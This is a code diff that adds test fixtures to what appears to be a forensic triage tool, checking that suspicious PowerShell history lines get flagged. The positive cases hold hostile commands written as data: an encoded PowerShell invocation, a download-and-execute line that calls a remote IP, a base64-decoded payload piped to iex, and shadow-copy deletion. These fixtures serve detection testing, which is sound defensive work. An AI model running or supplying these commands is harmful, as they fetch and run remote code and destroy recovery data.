@@ -314,6 +314,30 @@ def auth_log(line: str) -> dict[str, object]:
     }
 
 
+def powershell_history(command_line: str, *, user: str = "alice", at: str = "") -> dict[str, object]:
+    """PowerShell 이력 한 줄(execution.py:2302-2330).
+
+    위험 표시는 **수집기와 같은 식으로** 만든다 — 용어 목록을 손으로 적으면 수집기가
+    목록을 늘려도 픽스처는 모른다."""
+    from rapidtriage.artifacts.windows.execution import SUSPICIOUS_COMMAND_TERMS
+
+    lowered = command_line.lower()
+    return {
+        "kind": "windows-execution",
+        "row": {
+            "artifact_type": "powershell-history-command",
+            "path": rf"C:\Users\{user}\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt",
+            "details": {
+                "command_line": command_line,
+                "user": user,
+                "timestamp": at,
+                "source_line_start": 1,
+                "risk_flags": [f"suspicious-command:{term}" for term in SUSPICIOUS_COMMAND_TERMS if term in lowered],
+            },
+        },
+    }
+
+
 def history(command: str, at: str) -> dict[str, object]:
     return {
         "kind": "windows-execution",
@@ -690,6 +714,29 @@ CASES = {
                 auth_log("Mar  2 06:25:01 host CRON[1120]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)"),
                 auth_log("Mar  2 08:00:03 host sshd[991]: Accepted password for alice from 10.0.0.5 port 51233 ssh2"),
                 auth_log("Mar  2 08:01:11 host sshd[992]: Failed password for bob from 10.0.0.7 port 51240 ssh2"),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.powershell_hid_or_fetched_what_it_ran": {
+        # 감추거나, 받아서 돌리거나, 되돌릴 방법을 없앤 것.
+        "positive": {
+            "rows": [
+                powershell_history("powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBi", at="2026-03-02T11:04:00Z"),
+                powershell_history("IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/a')"),
+                powershell_history("[Convert]::FromBase64String($payload) | iex", user="bob"),
+                powershell_history("vssadmin delete shadows /all /quiet"),
+            ],
+            "flagged": [0, 1, 2, 3],
+        },
+        # 관리 업무에서 매일 쓰이는 것들은 보지 않는다 — 수집기는 표시를 붙이지만
+        # 그것만으로는 사유가 되지 않는다.
+        "negative": {
+            "rows": [
+                powershell_history("Get-ChildItem C:\\Users -Recurse"),
+                powershell_history("wmic logicaldisk get name,size"),
+                powershell_history("schtasks /query /fo LIST"),
+                powershell_history("rundll32.exe printui.dll,PrintUIEntry /?"),
             ],
             "flagged": [],
         },
